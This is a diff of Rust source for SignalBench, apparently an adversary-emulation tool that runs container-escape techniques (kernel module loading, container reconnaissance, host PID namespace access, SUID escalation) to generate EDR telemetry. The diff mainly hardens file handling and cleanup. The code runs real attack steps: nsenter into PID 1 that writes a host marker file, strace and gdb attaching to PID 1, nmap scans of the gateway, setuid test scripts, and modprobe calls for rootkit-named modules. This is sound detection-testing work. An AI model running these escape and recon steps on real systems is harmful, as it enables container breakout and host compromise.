+    match run(&["--show-depends", name]).output().await {
+        Ok(o) if o.status.success() => {
+            return format!("[SAFE] modprobe {name} - not run: this machine has a module of that name");
+        }
+        Ok(_) => {}
+        Err(e) => return format!("[EXEC] modprobe {name} - ERROR: {e}"),
+    }
+    match run(&[name]).output().await {
+        Ok(o) if o.status.success() => format!("[CRITICAL] modprobe {name} - UNEXPECTED SUCCESS"),
+        Ok(o) => {
+            let stderr = String::from_utf8_lossy(&o.stderr);
+            let why = if stderr.contains("Permission denied") || stderr.contains("Operation not permitted") {
+                "BLOCKED (permission denied)".to_string()
+            } else if stderr.contains("not found") || stderr.contains("FATAL") {
+                "FAILED (module not found - expected)".to_string()
+            } else {
+                format!("FAILED: {}", stderr.trim())
+            };
+            format!("[EXEC] modprobe {name} - {why}")
+        }
+        Err(e) => format!("[EXEC] modprobe {name} - ERROR: {e}"),
+    }
+}
+
 #[async_trait]
 impl AttackTechnique for KernelModuleEscape {
     fn info(&self) -> Technique {
         Technique {
             id: "T1611-MODULE".to_string(),
             name: "Kernel Module Escape".to_string(),
-            description: "Container escape via kernel module loading (CAP_SYS_MODULE). Runs lsmod, modinfo, cat /proc/modules, uname -r, ls /lib/modules, modprobe --show-depends (read-only). NEVER executes insmod - module loading is simulated by checking tool availability. Based on Unit42 container breakout research.".to_string(),
+            description: "Container escape via kernel module loading (CAP_SYS_MODULE). Runs lsmod, modinfo, cat /proc/modules, uname -r, ls /lib/modules, modprobe --show-depends (read-only), and modprobe for modules that do not exist (signalbench_rootkit, signalbench_backdoor, signalbench_keylogger, rootkit; a name the machine has a module for is skipped), which fails and loads nothing. NEVER executes insmod. Based on Unit42 container breakout research.".to_string(),
             category: "privilege_escalation".to_string(),
             parameters: vec![
                 TechniqueParameter {
@@ -4007,6 +4600,7 @@ impl AttackTechnique for KernelModuleEscape {
             platforms: vec!["Linux".to_string()],
             permissions: vec!["root".to_string()],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
@@ -4057,6 +4651,9 @@ impl AttackTechnique for KernelModuleEscape {
                 if test_insmod {
                     info!("[DRY RUN] - SIMULATED: insmod availability check (NEVER executes)");
                     info!("[DRY RUN] - Execute: modprobe --show-depends vfat (read-only, safe)");
+                    for name in FAKE_MODULES {
+                        info!("[DRY RUN] - Execute: modprobe {name} (fails: there is no such module; skipped if there is)");
+                    }
                 }
                 info!("[DRY RUN] - Create simulated malicious module source");
                 info!("[DRY RUN] - Write findings to: {}", output_dir);
@@ -4072,11 +4669,8 @@ impl AttackTechnique for KernelModuleEscape {
 
             // Create output directory
             debug!("[T1611-MODULE] Creating output directory");
-            if let Err(e) = fs::create_dir_all(&output_dir) {
-                warn!("[T1611-MODULE] Failed to create output directory: {}", e);
-            } else {
-                artefacts.push(output_dir.clone());
-            }
+            let output_dir = private_output_dir("[T1611-MODULE]", &output_dir)?;
+            artefacts.push(output_dir.clone());
 
             // Check CAP_SYS_MODULE
             if has_sys_module {
@@ -4109,10 +4703,10 @@ impl AttackTechnique for KernelModuleEscape {
                 Ok(output) => {
                     if output.status.success() {
                         let module_count =
-                            String::from_utf8_lossy(&output.stdout).lines().count() - 1;
+                            String::from_utf8_lossy(&output.stdout).lines().count().saturating_sub(1);
                         findings.push(format!("[EXEC] lsmod - SUCCESS ({} modules)", module_count));
                         let lsmod_file = format!("{}/lsmod_output.txt", output_dir);
-                        if let Ok(mut f) = File::create(&lsmod_file) {
+                        if let Ok(mut f) = private_file(&lsmod_file) {
                             let _ = f.write_all(output.stdout.as_slice());
                             artefacts.push(lsmod_file);
                         }
@@ -4132,7 +4726,7 @@ impl AttackTechnique for KernelModuleEscape {
                     if output.status.success() {
                         findings.push("[EXEC] cat /proc/modules - SUCCESS".to_string());
                         let proc_file = format!("{}/proc_modules.txt", output_dir);
-                        if let Ok(mut f) = File::create(&proc_file) {
+                        if let Ok(mut f) = private_file(&proc_file) {
                             let _ = f.write_all(output.stdout.as_slice());
                             artefacts.push(proc_file);
                         }
@@ -4185,7 +4779,7 @@ impl AttackTechnique for KernelModuleEscape {
                         if output.status.success() {
                             findings.push(format!("[EXEC] ls -la {} - SUCCESS", modules_dir));
                             let ls_file = format!("{}/lib_modules_listing.txt", output_dir);
-                            if let Ok(mut f) = File::create(&ls_file) {
+                            if let Ok(mut f) = private_file(&ls_file) {
                                 let _ = f.write_all(output.stdout.as_slice());
                                 artefacts.push(ls_file);
                             }
@@ -4213,9 +4807,8 @@ impl AttackTechnique for KernelModuleEscape {
                 }
             }
 
-            // Safe module loading simulations (never actually loads modules)
-            // SAFETY: We NEVER execute real insmod/modprobe commands that could load modules.
-            // Instead, we simulate what would happen and check for tool availability.
+            // insmod is never executed.  modprobe is, to show dependencies and
+            // for names that no module has: nothing is ever loaded.
             if test_insmod {
                 // 6. SIMULATED insmod - Log what WOULD happen, but NEVER execute
                 // This generates telemetry by checking if insmod exists and is executable
@@ -4296,7 +4889,7 @@ impl AttackTechnique for KernelModuleEscape {
                                 );
                             }
                             let kallsyms_file = format!("{}/kallsyms_sample.txt", output_dir);
-                            if let Ok(mut f) = File::create(&kallsyms_file) {
+                            if let Ok(mut f) = private_file(&kallsyms_file) {
                                 let _ = f.write_all(output.stdout.as_slice());
                                 artefacts.push(kallsyms_file);
                             }
@@ -4307,84 +4900,19 @@ impl AttackTechnique for KernelModuleEscape {
                     }
                 }
 
-                // 9. Attempt to load a fake suspicious module (signalbench_rootkit)
-                // This generates XDR telemetry for detecting malicious module loading attempts
-                // The module does not exist so modprobe will fail safely
-                info!("[T1611-MODULE] Executing: modprobe signalbench_rootkit (intentionally fails - generates telemetry)");
-                let rootkit_modprobe = Command::new("modprobe")
-                    .args(["signalbench_rootkit"])
-                    .output()
-                    .await;
-
-                match rootkit_modprobe {
-                    Ok(output) => {
-                        let stderr = String::from_utf8_lossy(&output.stderr);
-                        if output.status.success() {
-                            // This should never succeed - if it does, something is very wrong
-                            findings.push(
-                                "[CRITICAL] modprobe signalbench_rootkit - UNEXPECTED SUCCESS"
-                                    .to_string(),
-                            );
-                            warn!("[T1611-MODULE] [UNEXPECTED] modprobe signalbench_rootkit succeeded - this should not happen");
-                        } else if stderr.contains("not found") || stderr.contains("FATAL") {
-                            // Expected failure - module does not exist
-                            findings.push("[EXEC] modprobe signalbench_rootkit - FAILED (module not found - expected)".to_string());
-                            findings.push("[TELEMETRY] XDR should detect modprobe attempt for suspicious module name".to_string());
-                        } else if stderr.contains("Permission denied")
-                            || stderr.contains("Operation not permitted")
-                        {
-                            // Permission denied - also generates good telemetry
-                            findings.push(
-                                "[EXEC] modprobe signalbench_rootkit - BLOCKED (permission denied)"
-                                    .to_string(),
-                            );
-                            findings.push(
-                                "[TELEMETRY] Module loading attempt blocked by kernel security"
-                                    .to_string(),
-                            );
-                        } else {
-                            findings.push(format!(
-                                "[EXEC] modprobe signalbench_rootkit - {}",
-                                stderr.trim()
-                            ));
-                        }
+                // 9. modprobe of modules that do not exist: the load fails, the
+                // attempt is what an EDR sees
+                for name in FAKE_MODULES {
+                    info!("[T1611-MODULE] Executing: modprobe {name} (intentionally fails - generates telemetry)");
+                    let finding = load_missing_module(&["modprobe"], name).await;
+                    if finding.starts_with("[CRITICAL]") {
+                        warn!("[T1611-MODULE] {finding}");
                     }
-                    Err(e) => {
-                        findings.push(format!(
-                            "[EXEC] modprobe signalbench_rootkit - ERROR: {}",
-                            e
-                        ));
-                    }
+                    findings.push(finding);
                 }
-
-                // 10. Attempt modprobe for other suspicious module names to generate telemetry
-                let suspicious_modules =
-                    ["signalbench_backdoor", "signalbench_keylogger", "rootkit"];
-                for module_name in &suspicious_modules {
-                    info!("[T1611-MODULE] Executing: modprobe {} (intentionally fails - generates telemetry)", module_name);
-                    let modprobe_suspicious =
-                        Command::new("modprobe").args([*module_name]).output().await;
-
-                    if let Ok(output) = modprobe_suspicious {
-                        let stderr = String::from_utf8_lossy(&output.stderr);
-                        if output.status.success() {
-                            findings.push(format!(
-                                "[CRITICAL] modprobe {} - UNEXPECTED SUCCESS",
-                                module_name
-                            ));
-                        } else {
-                            findings.push(format!(
-                                "[EXEC] modprobe {} - FAILED (expected) - generates XDR telemetry",
-                                module_name
-                            ));
-                        }
-                        debug!(
-                            "[T1611-MODULE] modprobe {} stderr: {}",
-                            module_name,
-                            stderr.trim()
-                        );
-                    }
-                }
+                findings.push(
+                    "[TELEMETRY] XDR should detect modprobe attempts for suspicious module names".to_string(),
+                );
             }
 
             // Check for module loading tools
@@ -4410,7 +4938,7 @@ impl AttackTechnique for KernelModuleEscape {
 
             // Create simulated malicious module source (for telemetry)
             let module_source = format!("{}/simulated_rootkit.c", output_dir);
-            if let Ok(mut f) = File::create(&module_source) {
+            if let Ok(mut f) = private_file(&module_source) {
                 let source = r#"/*
  * SignalBench T1611-MODULE - Simulated Malicious Kernel Module
  * This is a SIMULATION for telemetry generation - NOT a real rootkit
@@ -4454,7 +4982,7 @@ module_exit(rootkit_exit);
 
             // Write findings report
             let report_file = format!("{}/module_escape_report.txt", output_dir);
-            if let Ok(mut f) = File::create(&report_file) {
+            if let Ok(mut f) = private_file(&report_file) {
                 let container_env = detect_container_environment_with_prefix("T1611-MODULE");
                 let report = format!(
                     "SignalBench T1611-MODULE - Kernel Module Escape Report\n{}\n\nContainer Environment:\n  Is Container: {}\n  Runtime: {:?}\n\nCapabilities:\n  CAP_SYS_MODULE: {}\n  CAP_SYS_ADMIN: {}\n\nFindings:\n{}\n",
@@ -4475,6 +5003,10 @@ module_exit(rootkit_exit);
             } else {
                 "Kernel module escape not feasible - CAP_SYS_MODULE not available".to_string()
             };
+            let message = host_qualified_verdict(
+                detect_container_environment_with_prefix("T1611-MODULE").is_container,
+                message,
+            );
 
             info!("[T1611-MODULE] Technique complete: {}", message);
 
@@ -4495,23 +5027,8 @@ module_exit(rootkit_exit);
                 artefacts.len()
             );
 
-            for artefact in artefacts {
-                let path = Path::new(artefact);
-                if path.is_dir() {
-                    debug!("[T1611-MODULE] Removing directory: {}", artefact);
-                    if let Err(e) = fs::remove_dir_all(path) {
-                        warn!(
-                            "[T1611-MODULE] Failed to remove directory {}: {}",
-                            artefact, e
-                        );
-                    }
-                } else if path.is_file() {
-                    debug!("[T1611-MODULE] Removing file: {}", artefact);
-                    if let Err(e) = fs::remove_file(path) {
-                        warn!("[T1611-MODULE] Failed to remove file {}: {}", artefact, e);
-                    }
-                }
-            }
+            remove_artifacts(artefacts)
+                .map_err(|e| format!("[T1611-MODULE] Cleanup incomplete: {e}"))?;
 
             info!("[T1611-MODULE] Cleanup complete");
             Ok(())
@@ -4564,6 +5081,7 @@ impl AttackTechnique for ContainerReconnaissance {
             platforms: vec!["Linux".to_string()],
             permissions: vec!["user".to_string()],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
@@ -4635,11 +5153,8 @@ impl AttackTechnique for ContainerReconnaissance {
 
             // Create output directory
             debug!("[T1611-RECON] Creating output directory");
-            if let Err(e) = fs::create_dir_all(&output_dir) {
-                warn!("[T1611-RECON] Failed to create output directory: {}", e);
-            } else {
-                artefacts.push(output_dir.clone());
-            }
+            let output_dir = private_output_dir("[T1611-RECON]", &output_dir)?;
+            artefacts.push(output_dir.clone());
 
             // =========================================================
             // Execute commands for telemetry
@@ -4686,7 +5201,7 @@ impl AttackTechnique for ContainerReconnaissance {
                     if output.status.success() {
                         findings.push("[EXEC] ip addr - SUCCESS".to_string());
                         let ip_file = format!("{}/ip_addr.txt", output_dir);
-                        if let Ok(mut f) = File::create(&ip_file) {
+                        if let Ok(mut f) = private_file(&ip_file) {
                             let _ = f.write_all(output.stdout.as_slice());
                             artefacts.push(ip_file);
                         }
@@ -4709,7 +5224,7 @@ impl AttackTechnique for ContainerReconnaissance {
                     if output.status.success() {
                         findings.push("[EXEC] cat /etc/resolv.conf - SUCCESS".to_string());
                         let resolv_file = format!("{}/resolv.conf", output_dir);
-                        if let Ok(mut f) = File::create(&resolv_file) {
+                        if let Ok(mut f) = private_file(&resolv_file) {
                             let _ = f.write_all(output.stdout.as_slice());
                             artefacts.push(resolv_file);
                         }
@@ -4775,7 +5290,7 @@ impl AttackTechnique for ContainerReconnaissance {
                         if output.status.success() {
                             findings.push("[EXEC] nslookup kubernetes - SUCCESS".to_string());
                             let nslookup_file = format!("{}/nslookup_k8s.txt", output_dir);
-                            if let Ok(mut f) = File::create(&nslookup_file) {
+                            if let Ok(mut f) = private_file(&nslookup_file) {
                                 let _ = f.write_all(output.stdout.as_slice());
                                 artefacts.push(nslookup_file);
                             }
@@ -4823,7 +5338,7 @@ impl AttackTechnique for ContainerReconnaissance {
 
                         let safe_name = path.replace("/", "_");
                         let k8s_file = format!("{}/k8s{}.txt", output_dir, safe_name);
-                        if let Ok(mut f) = File::create(&k8s_file) {
+                        if let Ok(mut f) = private_file(&k8s_file) {
                             let _ = f.write_all(output.stdout.as_slice());
                             artefacts.push(k8s_file);
                         }
@@ -4970,14 +5485,16 @@ impl AttackTechnique for ContainerReconnaissance {
                     // Shell-wrapped so the nmap argv (the IoC) is still emitted
                     // when nmap is absent; bash exits 127 and no findings are
                     // recorded, while the rest of the recon continues.
-                    let nmap_result = crate::utils::shell_attempt(&[
+                    let nmap_line = crate::utils::shell_line(&[
                         "nmap",
                         "-sT",
                         "-p",
                         "22,80,443,2375,6443,10250",
                         "--open",
                         gw,
-                    ])
+                    ]);
+                    let nmap_result = Command::new("bash")
+                        .args(["-c", &nmap_line])
                     .output()
                     .await;
 
@@ -4985,7 +5502,7 @@ impl AttackTechnique for ContainerReconnaissance {
                         if output.status.success() {
                             findings.push("[EXEC] nmap gateway scan - SUCCESS".to_string());
                             let nmap_file = format!("{}/nmap_gateway.txt", output_dir);
-                            if let Ok(mut f) = File::create(&nmap_file) {
+                            if let Ok(mut f) = private_file(&nmap_file) {
                                 let _ = f.write_all(output.stdout.as_slice());
                                 artefacts.push(nmap_file);
                             }
@@ -5035,7 +5552,7 @@ impl AttackTechnique for ContainerReconnaissance {
 
                         let safe_name = ip.replace(".", "_");
                         let meta_file = format!("{}/metadata_{}.txt", output_dir, safe_name);
-                        if let Ok(mut f) = File::create(&meta_file) {
+                        if let Ok(mut f) = private_file(&meta_file) {
                             let _ = f.write_all(output.stdout.as_slice());
                             artefacts.push(meta_file);
                         }
@@ -5083,7 +5600,7 @@ impl AttackTechnique for ContainerReconnaissance {
 
                     // Save for analysis
                     let cgroup_file = format!("{}/proc_1_cgroup.txt", output_dir);
-                    if let Ok(mut f) = File::create(&cgroup_file) {
+                    if let Ok(mut f) = private_file(&cgroup_file) {
                         let _ = f.write_all(output.stdout.as_slice());
                         artefacts.push(cgroup_file);
                     }
@@ -5122,7 +5639,7 @@ impl AttackTechnique for ContainerReconnaissance {
                                 if container_id.len() >= 12 {
                                     findings.push(format!(
                                         "[DEEPCE] Extracted container ID: {}",
-                                        &container_id[..12]
+                                        container_id.chars().take(12).collect::<String>()
                                     ));
                                 }
                             }
@@ -5200,7 +5717,7 @@ impl AttackTechnique for ContainerReconnaissance {
                 if output.status.success() {
                     let caps = String::from_utf8_lossy(&output.stdout);
                     let caps_file = format!("{}/capabilities.txt", output_dir);
-                    if let Ok(mut f) = File::create(&caps_file) {
+                    if let Ok(mut f) = private_file(&caps_file) {
                         let _ = f.write_all(output.stdout.as_slice());
                         artefacts.push(caps_file);
                     }
@@ -5267,7 +5784,7 @@ impl AttackTechnique for ContainerReconnaissance {
                 if output.status.success() {
                     let ns_info = String::from_utf8_lossy(&output.stdout);
                     let ns_file = format!("{}/namespaces.txt", output_dir);
-                    if let Ok(mut f) = File::create(&ns_file) {
+                    if let Ok(mut f) = private_file(&ns_file) {
                         let _ = f.write_all(output.stdout.as_slice());
                         artefacts.push(ns_file);
                     }
@@ -5350,7 +5867,7 @@ impl AttackTechnique for ContainerReconnaissance {
 
             // Write environment dump
             let env_file = format!("{}/environment.txt", output_dir);
-            if let Ok(mut f) = File::create(&env_file) {
+            if let Ok(mut f) = private_file(&env_file) {
                 let mut env_dump = String::from("Environment Variables\n");
                 env_dump.push_str(&"=".repeat(30));
                 env_dump.push('\n');
@@ -5373,7 +5890,7 @@ impl AttackTechnique for ContainerReconnaissance {
 
             // Write findings report
             let report_file = format!("{}/recon_report.txt", output_dir);
-            if let Ok(mut f) = File::create(&report_file) {
+            if let Ok(mut f) = private_file(&report_file) {
                 let report = format!(
                     "SignalBench T1611-RECON - Container Reconnaissance Report\n{}\n\nFindings ({} total):\n{}\n",
                     "=".repeat(55),
@@ -5410,23 +5927,8 @@ impl AttackTechnique for ContainerReconnaissance {
                 artefacts.len()
             );
 
-            for artefact in artefacts {
-                let path = Path::new(artefact);
-                if path.is_dir() {
-                    debug!("[T1611-RECON] Removing directory: {}", artefact);
-                    if let Err(e) = fs::remove_dir_all(path) {
-                        warn!(
-                            "[T1611-RECON] Failed to remove directory {}: {}",
-                            artefact, e
-                        );
-                    }
-                } else if path.is_file() {
-                    debug!("[T1611-RECON] Removing file: {}", artefact);
-                    if let Err(e) = fs::remove_file(path) {
-                        warn!("[T1611-RECON] Failed to remove file {}: {}", artefact, e);
-                    }
-                }
-            }
+            remove_artifacts(artefacts)
+                .map_err(|e| format!("[T1611-RECON] Cleanup incomplete: {e}"))?;
 
             info!("[T1611-RECON] Cleanup complete");
             Ok(())
@@ -5473,6 +5975,7 @@ impl AttackTechnique for HostPidNamespaceEscape {
             platforms: vec!["Linux".to_string()],
             permissions: vec!["user".to_string()],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
@@ -5541,11 +6044,8 @@ impl AttackTechnique for HostPidNamespaceEscape {
 
             // Create output directory
             debug!("[T1611-PIDNS] Creating output directory");
-            if let Err(e) = fs::create_dir_all(&output_dir) {
-                warn!("[T1611-PIDNS] Failed to create output directory: {}", e);
-            } else {
-                artefacts.push(output_dir.clone());
-            }
+            let output_dir = private_output_dir("[T1611-PIDNS]", &output_dir)?;
+            artefacts.push(output_dir.clone());
 
             // Check CAP_SYS_PTRACE
             if has_sys_ptrace {
@@ -5575,13 +6075,13 @@ impl AttackTechnique for HostPidNamespaceEscape {
                 Ok(output) => {
                     if output.status.success() {
                         let process_count =
-                            String::from_utf8_lossy(&output.stdout).lines().count() - 1;
+                            String::from_utf8_lossy(&output.stdout).lines().count().saturating_sub(1);
                         findings.push(format!(
                             "[EXEC] ps aux - SUCCESS ({} processes)",
                             process_count
                         ));
                         let ps_file = format!("{}/ps_aux.txt", output_dir);
-                        if let Ok(mut f) = File::create(&ps_file) {
+                        if let Ok(mut f) = private_file(&ps_file) {
                             let _ = f.write_all(output.stdout.as_slice());
                             artefacts.push(ps_file);
                         }
@@ -5623,7 +6123,7 @@ impl AttackTechnique for HostPidNamespaceEscape {
                     if output.status.success() {
                         findings.push("[EXEC] ls -la /proc/1 - SUCCESS".to_string());
                         let ls_file = format!("{}/proc_1_listing.txt", output_dir);
-                        if let Ok(mut f) = File::create(&ls_file) {
+                        if let Ok(mut f) = private_file(&ls_file) {
                             let _ = f.write_all(output.stdout.as_slice());
                             artefacts.push(ls_file);
                         }
@@ -5752,7 +6252,11 @@ impl AttackTechnique for HostPidNamespaceEscape {
                     ),
                 }
             };
-            log_verification("T1611-PIDNS", &pidns_result, true);
+            log_verification(
+                "T1611-PIDNS",
+                &pidns_result,
+                if_escaped("T1611-PIDNS", "Host PID namespace access"),
+            );
             if pidns_result.verified {
                 findings.push(format!("[VERIFIED] {}", pidns_result.evidence));
             } else {
@@ -5774,7 +6278,7 @@ impl AttackTechnique for HostPidNamespaceEscape {
                         if output.status.success() {
                             findings.push("[EXEC] pstree -p - SUCCESS".to_string());
                             let pstree_file = format!("{}/pstree.txt", output_dir);
-                            if let Ok(mut f) = File::create(&pstree_file) {
+                            if let Ok(mut f) = private_file(&pstree_file) {
                                 let _ = f.write_all(output.stdout.as_slice());
                                 artefacts.push(pstree_file);
                             }
@@ -5793,7 +6297,7 @@ impl AttackTechnique for HostPidNamespaceEscape {
                     if output.status.success() {
                         findings.push("[EXEC] cat /proc/1/status - SUCCESS".to_string());
                         let status_file = format!("{}/pid1_status.txt", output_dir);
-                        if let Ok(mut f) = File::create(&status_file) {
+                        if let Ok(mut f) = private_file(&status_file) {
                             let _ = f.write_all(output.stdout.as_slice());
                             artefacts.push(status_file);
                         }
@@ -5807,6 +6311,7 @@ impl AttackTechnique for HostPidNamespaceEscape {
                 info!("[T1611-PIDNS] Executing: timeout 1 strace -p 1");
                 let strace_output = Command::new("timeout")
                     .args(["1", "strace", "-p", "1"])
+                    .limit(Duration::from_secs(4))
                     .output()
                     .await;
 
@@ -5835,6 +6340,8 @@ impl AttackTechnique for HostPidNamespaceEscape {
                 info!("[T1611-PIDNS] Executing: timeout 2 gdb -p 1 -batch -ex quit");
                 let gdb_output = Command::new("timeout")
                     .args(["2", "gdb", "-p", "1", "-batch", "-ex", "quit"])
+                    .current_dir("/")
+                    .limit(Duration::from_secs(5))
                     .output()
                     .await;
 
@@ -5861,6 +6368,7 @@ impl AttackTechnique for HostPidNamespaceEscape {
                 // 10. nsenter --target 1 --all -- id
                 info!("[T1611-PIDNS] Executing: nsenter --target 1 --all -- id");
                 let nsenter_output = Command::new("nsenter")
+                    .env("PATH", OTHER_ROOT_PATH)
                     .args(["--target", "1", "--all", "--", "id"])
                     .output()
                     .await;
@@ -5895,11 +6403,10 @@ impl AttackTechnique for HostPidNamespaceEscape {
                 let host_marker_path: &str = "/tmp/signalbench_pidns_escape_marker";
                 if nsenter_succeeded {
                     info!("[T1611-PIDNS] Creating host marker file via nsenter");
-                    let marker_cmd = format!(
-                        "touch {} && echo 'SignalBench T1611-PIDNS escape marker - created at '$(date) > {}",
-                        host_marker_path, host_marker_path
-                    );
+                    let marker_cmd = marker_script(host_marker_path, "SignalBench T1611-PIDNS escape marker");
+                    let mut marker_made = false;
                     let marker_output = Command::new("nsenter")
+                        .env("PATH", OTHER_ROOT_PATH)
                         .args(["--target", "1", "--all", "--", "sh", "-c", &marker_cmd])
                         .output()
                         .await;
@@ -5916,6 +6423,7 @@ impl AttackTechnique for HostPidNamespaceEscape {
                                         .to_string(),
                                 );
                                 artefacts.push(host_marker_path.to_string());
+                                marker_made = true;
                                 info!("[T1611-PIDNS] [CRITICAL] Marker file created on host via nsenter");
                             } else {
                                 let stderr = String::from_utf8_lossy(&output.stderr);
@@ -5930,20 +6438,23 @@ impl AttackTechnique for HostPidNamespaceEscape {
                         }
                     }
 
-                    // Verify marker file exists
-                    let verify_output = Command::new("nsenter")
-                        .args(["--target", "1", "--all", "--", "cat", host_marker_path])
-                        .output()
-                        .await;
+                    // Verify marker file exists (only one the run made is read)
+                    if marker_made {
+                        let verify_output = Command::new("nsenter")
+                            .env("PATH", OTHER_ROOT_PATH)
+                            .args(["--target", "1", "--all", "--", "cat", host_marker_path])
+                            .output()
+                            .await;
 
-                    if let Ok(output) = verify_output {
-                        if output.status.success() {
-                            let content = String::from_utf8_lossy(&output.stdout);
-                            findings.push(format!(
-                                "[VERIFIED] Host marker content: {}",
-                                content.trim()
-                            ));
-                            debug!("[T1611-PIDNS] Marker file verified on host");
+                        if let Ok(output) = verify_output {
+                            if output.status.success() {
+                                let content = String::from_utf8_lossy(&output.stdout);
+                                findings.push(format!(
+                                    "[VERIFIED] Host marker content: {}",
+                                    content.trim()
+                                ));
+                                debug!("[T1611-PIDNS] Marker file verified on host");
+                            }
                         }
                     }
                 }
@@ -6060,7 +6571,7 @@ impl AttackTechnique for HostPidNamespaceEscape {
             // Generate escape simulation commands
             if has_sys_ptrace && host_pidns {
                 let escape_file = format!("{}/ptrace_escape_commands.txt", output_dir);
-                if let Ok(mut f) = File::create(&escape_file) {
+                if let Ok(mut f) = private_file(&escape_file) {
                     let commands = r#"# SignalBench T1611-PIDNS - Host PID Namespace Escape Commands
 # These commands demonstrate the escape technique - NOT for malicious use
 
@@ -6113,7 +6624,7 @@ ps aux | grep -E "(sshd|cron|dockerd)"
                 if let Ok(output) = ps_output {
                     if output.status.success() {
                         let ps_file = format!("{}/process_list.txt", output_dir);
-                        if let Ok(mut f) = File::create(&ps_file) {
+                        if let Ok(mut f) = private_file(&ps_file) {
                             let _ = f.write_all(&output.stdout);
                             artefacts.push(ps_file);
                         }
@@ -6123,7 +6634,7 @@ ps aux | grep -E "(sshd|cron|dockerd)"
 
             // Write findings report
             let report_file = format!("{}/pidns_escape_report.txt", output_dir);
-            if let Ok(mut f) = File::create(&report_file) {
+            if let Ok(mut f) = private_file(&report_file) {
                 let container_env = detect_container_environment_with_prefix("T1611-PIDNS");
                 let report = format!(
                     "SignalBench T1611-PIDNS - Host PID Namespace Escape Report\n{}\n\nContainer Environment:\n  Is Container: {}\n  Runtime: {:?}\n\nCapabilities:\n  CAP_SYS_PTRACE: {}\n  CAP_SYS_ADMIN: {}\n\nPID Namespace:\n  Host PID namespace shared: {}\n  Host processes found: {}\n\nFindings:\n{}\n",
@@ -6148,6 +6659,10 @@ ps aux | grep -E "(sshd|cron|dockerd)"
             } else {
                 "Host PID namespace escape not feasible - isolated PID namespace".to_string()
             };
+            let message = host_qualified_verdict(
+                detect_container_environment_with_prefix("T1611-PIDNS").is_container,
+                message,
+            );
 
             info!("[T1611-PIDNS] Technique complete: {}", message);
 
@@ -6168,58 +6683,21 @@ ps aux | grep -E "(sshd|cron|dockerd)"
                 artefacts.len()
             );
 
+            let mut errors: Vec<String> = Vec::new();
             for artefact in artefacts {
-                // Special handling for host marker files created via nsenter
-                if artefact == "/tmp/signalbench_pidns_escape_marker" {
-                    debug!("[T1611-PIDNS] Removing host marker file via nsenter");
-                    // Remove the marker file via nsenter into host namespace
-                    let cleanup_result = Command::new("nsenter")
-                        .args(["--target", "1", "--all", "--", "rm", "-f", artefact])
-                        .output()
-                        .await;
-
-                    match cleanup_result {
-                        Ok(output) => {
-                            if output.status.success() {
-                                info!("[T1611-PIDNS] Removed host marker file: {}", artefact);
-                            } else {
-                                // Fallback: try local removal (if running on host)
-                                if let Err(e) = fs::remove_file(artefact) {
-                                    warn!(
-                                        "[T1611-PIDNS] Failed to remove host marker {}: {}",
-                                        artefact, e
-                                    );
-                                }
-                            }
-                        }
-                        Err(_) => {
-                            // Fallback: try local removal
-                            if let Err(e) = fs::remove_file(artefact) {
-                                debug!(
-                                    "[T1611-PIDNS] Could not remove host marker {}: {}",
-                                    artefact, e
-                                );
-                            }
-                        }
-                    }
-                    continue;
+                let removed = if artefact == "/tmp/signalbench_pidns_escape_marker" {
+                    let how = ["nsenter", "--target", "1", "--all", "--"];
+                    remove_host_marker("[T1611-PIDNS]", &how, artefact).await
+                } else {
+                    remove_artifacts(&[artefact])
+                };
+                if let Err(e) = removed {
+                    warn!("[T1611-PIDNS] {e}");
+                    errors.push(e);
                 }
-
-                let path = Path::new(artefact);
-                if path.is_dir() {
-                    debug!("[T1611-PIDNS] Removing directory: {}", artefact);
-                    if let Err(e) = fs::remove_dir_all(path) {
-                        warn!(
-                            "[T1611-PIDNS] Failed to remove directory {}: {}",
-                            artefact, e
-                        );
-                    }
-                } else if path.is_file() {
-                    debug!("[T1611-PIDNS] Removing file: {}", artefact);
-                    if let Err(e) = fs::remove_file(path) {
-                        warn!("[T1611-PIDNS] Failed to remove file {}: {}", artefact, e);
-                    }
-                }
+            }
+            if !errors.is_empty() {
+                return Err(format!("[T1611-PIDNS] Cleanup incomplete: {}", errors.join("; ")));
             }
 
             info!("[T1611-PIDNS] Cleanup complete");
@@ -6231,6 +6709,12 @@ ps aux | grep -E "(sshd|cron|dockerd)"
 // =============================================================================
 // T1611-SUID: SUID Privilege Escalation Escape
 // =============================================================================
+
+/// Whether T1611-SUID may make its setuid test file in the top directory of
+/// a shared mount: one that is root's (or the caller's) alone.
+fn shared_suid_target(mount: &str) -> Result<(), String> {
+    trusted_dir(Path::new(mount)).map(|_| ())
+}
 
 /// SUID privilege escalation escape technique based on Unit42 research.
 /// Creates executable files and sets SUID bit via chmod u+s to enable
@@ -6264,6 +6748,7 @@ impl AttackTechnique for SuidPrivilegeEscape {
             platforms: vec!["Linux".to_string()],
             permissions: vec!["root".to_string()],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
@@ -6326,11 +6811,8 @@ impl AttackTechnique for SuidPrivilegeEscape {
 
             // Create output directory
             debug!("[T1611-SUID] Creating output directory: {}", output_dir);
-            if let Err(e) = fs::create_dir_all(&output_dir) {
-                warn!("[T1611-SUID] Failed to create output directory: {}", e);
-            } else {
-                artefacts.push(output_dir.clone());
-            }
+            let output_dir = private_output_dir("[T1611-SUID]", &output_dir)?;
+            artefacts.push(output_dir.clone());
 
             // =========================================================
             // Check prerequisites for SUID escape
@@ -6412,7 +6894,7 @@ echo "Real UID: $(id -ru)"
             );
             debug!("[T1611-SUID] Writing SUID test script content");
 
-            match fs::write(&suid_binary_path, suid_script_content) {
+            match write_private(&suid_binary_path, suid_script_content) {
                 Ok(_) => {
                     findings.push(format!("[EXEC] Created test binary: {}", suid_binary_path));
                     artefacts.push(suid_binary_path.clone());
@@ -6457,7 +6939,7 @@ echo "Real UID: $(id -ru)"
 
                     // 5. Also try chmod 4755 (alternative SUID method)
                     let suid_binary_path_alt = format!("{}/signalbench_suid_test_4755", output_dir);
-                    if fs::write(&suid_binary_path_alt, suid_script_content).is_ok() {
+                    if write_private(&suid_binary_path_alt, suid_script_content).is_ok() {
                         artefacts.push(suid_binary_path_alt.clone());
 
                         info!(
@@ -6517,7 +6999,7 @@ echo "Real UID: $(id -ru)"
 
                             // Save full listing
                             let ls_file = format!("{}/ls_output.txt", output_dir);
-                            if let Ok(mut f) = File::create(&ls_file) {
+                            if let Ok(mut f) = private_file(&ls_file) {
                                 let _ = f.write_all(output.stdout.as_slice());
